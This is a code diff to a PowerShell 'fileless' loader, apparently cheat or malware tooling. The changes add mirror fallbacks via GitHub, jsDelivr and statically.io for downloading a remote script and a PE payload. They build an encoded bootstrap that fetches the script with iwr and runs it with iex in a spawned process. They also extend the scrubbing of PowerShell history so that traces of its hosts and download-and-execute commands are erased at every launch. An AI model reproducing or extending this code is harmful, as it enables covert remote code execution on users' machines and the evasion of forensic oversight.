@@ -82,16 +82,58 @@ function Test-PeMagic([byte[]]$b) {
     return ($b[0] -eq 0x4D -and $b[1] -eq 0x5A)
 }
 
+function Get-MirrorList([string]$url) {
+    $out = New-Object System.Collections.Generic.List[string]
+    $out.Add($url)
+    $m = [regex]::Match($url, '^https?://raw\.githubusercontent\.com/([^/]+)/([^/]+)/([^/]+)/(.+)$')
+    if ($m.Success) {
+        $u = $m.Groups[1].Value
+        $r = $m.Groups[2].Value
+        $b = $m.Groups[3].Value
+        $p = $m.Groups[4].Value
+        $out.Add("https://github.com/$u/$r/raw/$b/$p")
+        $out.Add("https://cdn.jsdelivr.net/gh/$u/$r@$b/$p")
+        $out.Add("https://cdn.statically.io/gh/$u/$r/$b/$p")
+    }
+    return $out
+}
+
 function Get-WebBytes([string]$url) {
-    $wc = New-Object System.Net.WebClient
-    $wc.Headers.Add('User-Agent', 'kurkuri-fileless')
-    try { return $wc.DownloadData($url) } finally { $wc.Dispose() }
+    $last = 'no response'
+    foreach ($u in (Get-MirrorList $url)) {
+        for ($try = 0; $try -lt 2; $try++) {
+            try {
+                $wc = New-Object System.Net.WebClient
+                $wc.Headers.Add('User-Agent', 'kurkuri-fileless')
+                $wc.Headers.Add('Cache-Control', 'no-cache')
+                $stamp = '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds()
+                try { return $wc.DownloadData($u + $stamp) } finally { $wc.Dispose() }
+            } catch {
+                $last = $_.Exception.Message
+                Start-Sleep -Milliseconds 250
+            }
+        }
+    }
+    throw "download failed: $last"
 }
 
 function Get-WebString([string]$url) {
-    $wc = New-Object System.Net.WebClient
-    $wc.Headers.Add('User-Agent', 'kurkuri-fileless')
-    try { return $wc.DownloadString($url) } finally { $wc.Dispose() }
+    $last = 'no response'
+    foreach ($u in (Get-MirrorList $url)) {
+        for ($try = 0; $try -lt 2; $try++) {
+            try {
+                $wc = New-Object System.Net.WebClient
+                $wc.Headers.Add('User-Agent', 'kurkuri-fileless')
+                $wc.Headers.Add('Cache-Control', 'no-cache')
+                $stamp = '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds()
+                try { return $wc.DownloadString($u + $stamp) } finally { $wc.Dispose() }
+            } catch {
+                $last = $_.Exception.Message
+                Start-Sleep -Milliseconds 250
+            }
+        }
+    }
+    throw "download failed: $last"
 }
 
 function Get-Sha256Hex([string]$text, [string]$case = 'X2') {
@@ -115,7 +157,7 @@ function Get-LocalHwid {
 function Get-License([string]$url) {
     for ($i = 0; $i -lt 2; $i++) {
         try {
-            $raw = Get-WebString ($url + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
+            $raw = Get-WebString $url
             $obj = $raw | ConvertFrom-Json
             if ($obj -and $obj.keys) { return $obj }
         } catch {
@@ -176,7 +218,7 @@ function Get-PayloadBytes([string]$url) {
         throw 'local payload not found'
     }
     try {
-        return Get-WebBytes ($url + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
+        return Get-WebBytes $url
     } catch {
         if (Test-Path -LiteralPath $LocalFallback -PathType Leaf) {
             return [IO.File]::ReadAllBytes($LocalFallback)
@@ -436,14 +478,21 @@ function Convert-Rot13([string]$s) {
     return $sb.ToString()
 }
 
-$script:ScrubWords = @('kurkuri', 'kurkuri_core', 'kurkuri_ui', 'mangos-slave', 'keyconsole', 'build_fileless', 'fileless.key', 'servyy.pages.dev', 'b9xr/kurkuri')
-$script:ScrubLinePattern = '(?i)kurkuri|mangos-slave|keyconsole|build_fileless|servyy\.pages\.dev|b9xr/kurkuri|raw\.githubusercontent\.com/[^\s]*kurkuri|(irm|iwr|Invoke-WebRequest|Invoke-RestMethod|Invoke-Expression)\b.*(https?://|\.Content)'
+$script:ScrubWords = @('kurkuri', 'kurkuri_core', 'kurkuri_ui', 'mangos-slave', 'keyconsole', 'build_fileless', 'fileless.key', 'servyy.pages.dev', 'b9xr/kurkuri', 'cdn.jsdelivr.net/gh/b9xr', 'cdn.statically.io/gh/b9xr', 'github.com/b9xr/kurkuri')
+$script:ScrubLinePattern = '(?i)kurkuri|mangos-slave|keyconsole|build_fileless|servyy\.pages\.dev|b9xr/kurkuri|jsdelivr\.net/gh/b9xr|statically\.io/gh/b9xr|github\.com/b9xr|raw\.githubusercontent\.com/[^\s]*kurkuri|(irm|iwr|Invoke-WebRequest|Invoke-RestMethod|Invoke-Expression)\b.*(https?://|\.Content)'
 
 function Remove-PsHistoryTraces {
     $histFiles = @(
         (Join-Path $env:APPDATA 'Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt'),
         (Join-Path $env:APPDATA 'Microsoft\PowerShell\PSReadLine\ConsoleHost_history.txt')
     )
+    try {
+        $opt = Get-PSReadLineOption -ErrorAction Stop
+        if ($opt.HistorySavePath -and ($histFiles -notcontains $opt.HistorySavePath)) { $histFiles += $opt.HistorySavePath }
+    } catch { }
+    try {
+        $histFiles += @(Get-ChildItem -LiteralPath (Join-Path $env:APPDATA 'Microsoft\Windows\PowerShell\PSReadLine') -Filter '*.txt' -File -Force -ErrorAction SilentlyContinue | ForEach-Object { $_.FullName })
+    } catch { }
     foreach ($f in $histFiles) {
         if (-not (Test-Path -LiteralPath $f)) { continue }
         try {
@@ -707,6 +756,7 @@ function Start-HostProcess {
     $ev = $null
     try {
         $ev = New-Object Threading.EventWaitHandle($false, [Threading.EventResetMode]::ManualReset, $evName)
+        $bootUrls = (@(Get-MirrorList $script:ScriptUrl) -join ';')
         $boot = @"
 `$env:Z1='1'
 `$env:Z2='$($script:KeyHash)'
@@ -714,11 +764,20 @@ function Start-HostProcess {
 `$env:Z4='$PayloadUrl'
 `$env:Z5='$WatchSecs'
 `$env:Z6='$evName'
-`$env:Z7='$($script:ScriptUrl)'
+`$env:Z7='$bootUrls'
 `$env:Z8='$LocalPayload'
-`$c=(iwr -useb `$env:Z7).Content
+`$c=`$null
+foreach (`$u in (`$env:Z7 -split ';')) {
+    if (`$c) { break }
+    for (`$k = 0; `$k -lt 2 -and -not `$c; `$k++) {
+        try {
+            `$r = iwr -useb (`$u + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds()) -TimeoutSec 20
+            `$c = `$r.Content
+        } catch { Start-Sleep -Milliseconds 300 }
+    }
+}
 if (`$c -is [byte[]]) { `$c=[Text.Encoding]::UTF8.GetString(`$c) }
-iex `$c
+if (`$c) { iex `$c }
 "@
         $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($boot))
         $psi = New-Object Diagnostics.ProcessStartInfo
@@ -827,6 +886,7 @@ function Host-Main {
 }
 
 function Main-Launcher {
+    try { Remove-PsHistoryTraces } catch { }
     if ($script:ScrubOnly) {
         Invoke-Scrub
         Clear-LauncherConsole
